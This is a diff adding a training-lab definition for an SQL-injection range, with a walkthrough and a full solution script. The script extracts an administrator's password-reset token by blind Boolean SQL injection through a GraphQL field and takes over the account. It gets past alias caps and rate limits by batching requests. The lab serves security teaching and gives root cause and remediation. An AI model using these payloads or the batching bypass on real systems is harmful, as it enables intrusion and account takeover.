@@ -1,0 +1,370 @@
+# GQL-VH-01 — Referral code checks against the alias cap
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}. The solution script is labs/GQL-VH-01/solve.py, shown as the walkthrough's last step.
+id: GQL-VH-01
+order: 65
+title: Referral code checks against the alias cap
+category: graphql-api
+technique: blind
+techniques:
+- blind
+api: graphql
+difficulty: Very Hard
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: A yes-or-no field behind an alias cap and a rate limit, on an API that takes batches.
+scenario: 'Partners check referral codes before printing them, through referralCodeValid on the NexaMart Partner API. After
+  GQL-05''s alias trick, the API allows only 3 referralCodeValid fields per operation and 5 such requests a minute per partner
+  key. The Partner API also accepts batches: a JSON array of up to 20 operations in one request.'
+objective: Sign in to the shop as <code>administrator</code>. There is a pending password reset for that account; its token
+  (20 lowercase letters and digits) is in <code>password_resets</code> (<code>user_id = 1</code>). Recover it, open <code>/account/reset-password?token=…</code>,
+  choose a new password and sign in.
+application:
+  feature: partners.referral_code
+  feature_name: Partner API referral code checks
+  route: POST /partners/graphql (referralCodeValid)
+  parameter: code (GraphQL argument)
+  query_context: String literal in WHERE code = '…' AND channel IN ('referral', 'affiliate'); true/false
+  verbose_errors: false
+  entry_point: /partners
+completion:
+  validator: admin_session
+  condition: An authenticated session exists in this lab instance for the administrator account.
+  evidence: The shop's sign-in handler records which account a new session belongs to; a session for administrator in this
+    lab instance completes the lab.
+prerequisites:
+- curl or Burp Suite, with the traffic of the tab the Launch button opened, and Python 3 for the script; the sandbox partner
+  key on the shop's Partner Hub page.
+- GQL-05 and BLD-01 help.
+learning_objectives:
+- Measure what a rate limit and an alias cap count, and what they do not.
+- Use GraphQL request batching to multiply the questions per request.
+- Plan a Boolean extraction for a fixed question budget (several thresholds per question round).
+accounts:
+- username: administrator
+  password: unknown — random per reset
+  role: Target account
+  you: false
+hints:
+- 'Send four aliased referralCodeValid fields in one operation, then six requests in a minute: two different limits answer.'
+- The limits count fields per operation and requests per minute. What is an operation?
+- 'The Partner Hub says a request may carry a batch: a JSON array of operations.'
+- '20 operations × 3 checks = 60 questions a request. Three thresholds per character per round split the 36 candidates into
+  quarters: 3 rounds.'
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the shop answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'A shell helper for the requests below: <code>gq</code> posts one operation to the Partner API with the sandbox
+      partner key from the shop''s <b>Partner Hub</b> page (footer: Business › Partners) and builds the JSON body with Python,
+      so quotes in variables need no escaping.'
+    code: |-
+      K=nxp_sandbox_5c1e8a73d24f9b06e7a1   # X-Partner-Key, from the Partner Hub page (/partners)
+      gq() {  # gq '<query>' ['<variables as JSON>']
+        curl -s -b "$C" "$SHOP/partners/graphql" -H 'Content-Type: application/json' -H "X-Partner-Key: $K" --data "$(python3 -c 'import json,sys; print(json.dumps({"query": sys.argv[1], "variables": json.loads(sys.argv[2])}))' "$1" "${2:-{\}}")"; echo; }
+  - text: '<code>referralCodeValid</code> is true for a referral or affiliate campaign code such as <code>partner-portal</code>.
+      Quotes in the query text are refused by the partner gateway, so send the code as a variable: <code>x'' OR 1=1-- -</code>
+      is true, <code>x'' OR 1=2-- -</code> false.'
+    code: |-
+      gq 'query($c: String!) { referralCodeValid(code: $c) }' '{"c": "partner-portal"}'
+      gq 'query($c: String!) { referralCodeValid(code: $c) }' "{\"c\": \"x' OR 1=1-- -\"}"   # true
+      gq 'query($c: String!) { referralCodeValid(code: $c) }' "{\"c\": \"x' OR 1=2-- -\"}"   # false
+  - text: 'The limits: a fourth aliased check gets <code>ALIAS_LIMIT</code>, a sixth request in a minute HTTP 429. A token
+      needs about 120 questions; at 3 a request and 5 requests a minute that is 8 minutes, and the token may change before
+      then.'
+    code: 'gq ''{ a: referralCodeValid(code: "a") b: referralCodeValid(code: "b") c: referralCodeValid(code: "c") d: referralCodeValid(code:
+      "d") }'''
+  - text: 'Batches: the body may be a JSON array of up to 20 operations, each with its own 3 checks, and the whole array
+      is one request. One operation per token position, three thresholds each, splits the 36 possible characters into quarters:
+      three requests read the token.'
+    code: |-
+      Q='query($a: String!, $b: String!, $c: String!) { a: referralCodeValid(code: $a) b: referralCodeValid(code: $b) c: referralCodeValid(code: $c) }'
+      T="(SELECT token FROM password_resets WHERE user_id=1)"
+      python3 - "$Q" "$T" <<'EOF' > batch.json
+      import json, sys
+      q, t = sys.argv[1], sys.argv[2]
+      print(json.dumps([{"query": q, "variables": {k: f"x' OR ASCII(SUBSTRING({t},{p},1))>{c}-- -"
+          for k, c in (("a", 56), ("b", 101), ("c", 110))}} for p in range(1, 21)]))
+      EOF
+      curl -s -b "$C" "$SHOP/partners/graphql" -H 'Content-Type: application/json' -H "X-Partner-Key: $K" --data @batch.json
+  - text: Open <code>/account/reset-password?token=…</code> in the launched tab with the token, choose a new password and
+      sign in as <code>administrator</code>. Solved.
+  - text: The complete solution script (<code>labs/GQL-VH-01/solve.py</code>, standard library only). It repeats every step
+      above against the launched lab and prints what it recovered.
+    code: |
+      #!/usr/bin/env python3
+      """GQL-VH-01: Referral code checks against the alias cap. Complete solution script.
+
+      Recovers the administrator's reset token through referralCodeValid on the Partner API. The code is
+      concatenated and the answer is true or false. Each operation may hold 3 checks and each key 5 such requests a
+      minute, but a request may carry a batch of 20 operations: 60 questions a request, so a 4-way search per
+      character reads the token in 3 requests.
+
+      Usage: python3 solve.py --shop http://127.0.0.1:8380 --cookie '<nexamart_session of the launched tab>'
+
+      Standard library only, no internet needed; runs in under a minute.
+      """
+      import argparse
+      import http.cookies
+      import json
+      import re
+      import sys
+      import time
+      import urllib.error
+      import urllib.parse
+      import urllib.request
+
+      LEARNER = ("casey.morgan", "NexaShop!24")
+      NEW_PASSWORD = "Takeover-Pass-2024!"
+      TOKEN_ALPHABET = "0123456789abcdefghijklmnopqrstuvwxyz"  # reset tokens: 20 lowercase letters and digits
+
+
+      class Failed(Exception):
+          """A step did not answer as the vulnerable build does (for example on the patched build)."""
+
+
+      class _NoRedirect(urllib.request.HTTPRedirectHandler):
+          def redirect_request(self, *args, **kwargs):
+              return None
+
+
+      class Shop:
+          """A small HTTP client for the shop: keeps its cookies and does not follow redirects."""
+
+          def __init__(self, base: str, cookie: str):
+              self.base = base.rstrip("/")
+              self.cookies = {"nexamart_session": cookie}
+              self.opener = urllib.request.build_opener(_NoRedirect)
+
+          def request(self, method, path, body=None, headers=None):
+              headers = dict(headers or {})
+              headers["Cookie"] = "; ".join(f"{k}={v}" for k, v in self.cookies.items())
+              if isinstance(body, str):
+                  body = body.encode("utf-8")
+              req = urllib.request.Request(self.base + path, data=body, headers=headers, method=method)
+              try:
+                  with self.opener.open(req, timeout=60) as r:
+                      status, hdrs, data = r.status, r.headers, r.read()
+              except urllib.error.HTTPError as e:
+                  status, hdrs, data = e.code, e.headers, e.read()
+              for raw in hdrs.get_all("Set-Cookie") or []:
+                  jar = http.cookies.SimpleCookie()
+                  jar.load(raw)
+                  self.cookies.update({name: morsel.value for name, morsel in jar.items()})
+              return status, {k.lower(): v for k, v in hdrs.items()}, data.decode("utf-8", "replace")
+
+
+      def call(shop, method, path, key=None, body=None, headers=None):
+          """One API request; JSON bodies are encoded here. Returns (status, headers, parsed JSON or None, text)."""
+          headers = dict(headers or {})
+          if key:
+              headers["Authorization"] = f"Bearer {key}"
+          if body is not None and not isinstance(body, (str, bytes)):
+              body = json.dumps(body)
+              headers.setdefault("Content-Type", "application/json")
+          status, hdrs, text = shop.request(method, path, body, headers)
+          try:
+              data = json.loads(text)
+          except ValueError:
+              data = None
+          return status, hdrs, data, text
+
+
+      def post_form(shop, path, fields, page=None):
+          status, _, html = shop.request("GET", page or path)
+          m = re.search(r'name="csrf_token" value="([^"]+)"', html)
+          if not m:
+              raise Failed(f"no form on {page or path} (HTTP {status})")
+          body = urllib.parse.urlencode(dict(fields, csrf_token=m.group(1)))
+          return shop.request("POST", path, body, {"Content-Type": "application/x-www-form-urlencoded"})
+
+
+      def sign_in(shop, username, password):
+          status, headers, _ = post_form(shop, "/account/login", {"username": username, "password": password})
+          if status != 302:
+              raise Failed(f"could not sign in as {username}")
+          return headers.get("location", "")
+
+
+      def api_key(shop):
+          """The signed-in account's API key, from the account page."""
+          _, _, html = shop.request("GET", "/account")
+          m = re.search(r'value="(nxk_[0-9]+_[0-9a-f]{24})"', html)
+          if not m:
+              raise Failed("no API key on the account page")
+          return m.group(1)
+
+
+      def bisect(oracle, alphabet=TOKEN_ALPHABET, length=20):
+          """Read a secret one character at a time; oracle(position, code) answers: is that character's code > code?"""
+          out = ""
+          for pos in range(1, length + 1):
+              lo, hi = 0, len(alphabet) - 1
+              while lo < hi:
+                  mid = (lo + hi) // 2
+                  if oracle(pos, ord(alphabet[mid])):
+                      lo = mid + 1
+                  else:
+                      hi = mid
+              out += alphabet[lo]
+              print(f"  {pos:2d}/{length} {out}", file=sys.stderr)
+          return out
+
+
+      def take_over(shop, token):
+          """Use the reset token, choose a new password and sign in as administrator."""
+          page = f"/account/reset-password?token={token}"
+          if 'name="confirm"' not in shop.request("GET", page)[2]:
+              raise Failed(f"the reset page rejected the token {token!r}")
+          status, _, _ = post_form(shop, "/account/reset-password",
+                                   {"token": token, "password": NEW_PASSWORD, "confirm": NEW_PASSWORD}, page=page)
+          if status != 302:
+              raise Failed("the new password was not accepted")
+          if "/admin" not in sign_in(shop, "administrator", NEW_PASSWORD):
+              raise Failed("signed in, but not to the back office")
+
+
+      def main(solve):
+          parser = argparse.ArgumentParser(description=__doc__.splitlines()[0])
+          parser.add_argument("--shop", default="http://127.0.0.1:8380", help="the shop's URL (default: %(default)s)")
+          parser.add_argument("--cookie", required=True, help="the nexamart_session cookie of the tab the lab opened")
+          parser.add_argument("--collab", default="", help="your collaborator domain, from the lab page (out-of-band labs)")
+          args = parser.parse_args()
+          started = time.monotonic()
+          try:
+              result = solve(Shop(args.shop, args.cookie), args)
+          except Failed as exc:
+              sys.exit(f"Failed: {exc}")
+          print(f"Done in {time.monotonic() - started:.0f} s: {result}")
+
+
+      PARTNER_API = "/partners/graphql"
+
+
+      def partner_key(shop):
+          """The sandbox partner key, from the shop's Partner Hub page."""
+          m = re.search(r'id="partner-key">([^<]+)<', shop.request("GET", "/partners")[2])
+          if not m:
+              raise Failed("no sandbox partner key on the Partner Hub page")
+          return m.group(1).strip()
+
+
+      def gql(shop, key, query, variables=None, extensions=None):
+          """One Partner API operation, or a batch: a list of (query, variables) pairs. Returns (HTTP status, JSON)."""
+          if isinstance(query, list):
+              body = [{"query": q, "variables": v or {}} for q, v in query]
+          else:
+              body = {"query": query, "variables": variables or {}}
+              if extensions:
+                  body["extensions"] = extensions
+                  if query is None:
+                      del body["query"]
+          headers = {"Content-Type": "application/json"}
+          if key:
+              headers["X-Partner-Key"] = key
+          status, _, text = shop.request("POST", PARTNER_API, json.dumps(body), headers)
+          try:
+              return status, json.loads(text)
+          except ValueError:
+              raise Failed(f"HTTP {status}: {text[:200]}") from None
+
+
+      def errors(answer):
+          """The error messages of one answer, joined."""
+          return " | ".join(e.get("message", "") for e in (answer or {}).get("errors") or []) if isinstance(answer, dict) else ""
+
+
+      def data(answer, *path):
+          """answer["data"][path…], or None."""
+          value = answer.get("data") if isinstance(answer, dict) else None
+          for step in path:
+              if value is None:
+                  return None
+              value = value[step] if isinstance(step, int) else value.get(step)
+          return value
+
+
+      CHECK = "query($c: String!) { referralCodeValid(code: $c) }"
+      TOKEN = "(SELECT token FROM password_resets WHERE user_id=1)"
+
+
+      def splits(n):
+          """Where to cut n candidates into at most 4 parts: answers to 'above the last of part k?' pick the part."""
+          return list(range(1, n)) if n <= 4 else sorted({(n * k) // 4 for k in (1, 2, 3)})
+
+
+      def solve(shop, args):
+          key = partner_key(shop)  # page: the Partner Hub
+          # 1. One batch (one request): a valid code, an unknown one, and a condition that is true or false.
+          status, answers = gql(shop, key, [(CHECK, {"c": "partner-portal"}), (CHECK, {"c": "no-such-code"}),
+                                            (CHECK, {"c": "x' OR 1=1-- -"}), (CHECK, {"c": "x' OR 1=2-- -"})])
+          if status != 200 or not isinstance(answers, list):
+              raise Failed(f"HTTP {status}: {errors(answers)}")
+          seen = [data(a, "referralCodeValid") for a in answers]
+          print("valid, unknown, true, false:", seen, file=sys.stderr)
+          if seen != [True, False, True, False]:
+              raise Failed("the referral code is not concatenated")
+          # 2. 20 operations of 3 aliased checks: for each position, which quarter of the candidates holds it.
+          candidates = {pos: list(TOKEN_ALPHABET) for pos in range(1, 21)}
+          for _ in range(3):
+              batch, plan = [], []
+              for pos, cand in candidates.items():
+                  cuts = splits(len(cand)) or [1]
+                  names = [f"g{i}" for i in range(len(cuts))]
+                  query = ("query(" + ", ".join(f"${n}: String!" for n in names) + ") { "
+                           + " ".join(f"{n}: referralCodeValid(code: ${n})" for n in names) + " }")
+                  batch.append((query, {n: f"x' OR ASCII(SUBSTRING({TOKEN},{pos},1))>{ord(cand[c - 1])}-- -"
+                                        for n, c in zip(names, cuts)}))
+                  plan.append((pos, cuts, names))
+              status, answers = gql(shop, key, batch)
+              if status != 200 or not isinstance(answers, list):
+                  raise Failed(f"HTTP {status}: {errors(answers)}")
+              for (pos, cuts, names), answer in zip(plan, answers):
+                  cand = candidates[pos]
+                  if len(cand) == 1:
+                      continue
+                  above = sum(1 for n in names if data(answer, n))
+                  bounds = [0] + cuts + [len(cand)]
+                  candidates[pos] = cand[bounds[above]:bounds[above + 1]]
+              print("  " + "".join(c[0] if len(c) == 1 else "?" for c in candidates.values()), file=sys.stderr)
+          token = "".join(c[0] for c in candidates.values())
+          take_over(shop, token)  # page: the password reset form
+          return f"reset token {token}; signed in as administrator"
+
+
+      if __name__ == "__main__":
+          main(solve)
+source_to_sink:
+- 'Source: the code argument of referralCodeValid — sent to POST /partners/graphql.'
+- 'Feature: Partner API referral code checks.'
+- 'Defences: the partner key; the gateway''s query-text rules (quotes, comments, ;, union/select/sleep in the query text);
+  3 referralCodeValid fields per operation; 5 requests a minute per key. Batches of up to 20 operations count as one request.'
+- While this lab runs in vulnerable mode the handler dispatches to referral_code_valid() in vulnerable/api_graphql_hard.py;
+  otherwise the parameterised referral_code_valid() in repositories/api_hard.py runs.
+- 'Sink: the value is concatenated into the SQL text (WHERE code = ''…'' AND channel IN (''referral'', ''affiliate'')) and
+  executed by Database.raw() on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: true or false; database errors give false.'
+root_cause: The code is concatenated into SQL. The limits count fields per operation and HTTP requests, so batching multiplies
+  the questions per request without touching either limit.
+remediation: The secure build binds the code. Count what costs (resolver calls per key and minute, across a batch), not
+  what is easy to count.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template, creates
+    a new least-privilege account and writes newly randomised secrets (the reset token, the staff coupon, the integration
+    keys and Dana Whitfield's contact details). The instance's generation number goes up, so any shop session still bound
+    to the old instance is signed out, and everything the chain stored (addresses, saved reports, webhooks, returns, alerts)
+    is gone. Your progress record (solved before, hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-GQL-VH-01
+  vulnerable: nexamart.storefront.vulnerable.api_graphql_hard.referral_code_valid
+  secure: nexamart.storefront.repositories.api_hard.referral_code_valid
+  solution_script: labs/GQL-VH-01/solve.py
+regression_test: tests/test_labs.py::test_lab_is_exploitable_and_validated and ::test_secure_version_blocks_the_exploit
+  (solve.py in process), tests/test_hard_gateway.py (solve.py through the gateway)
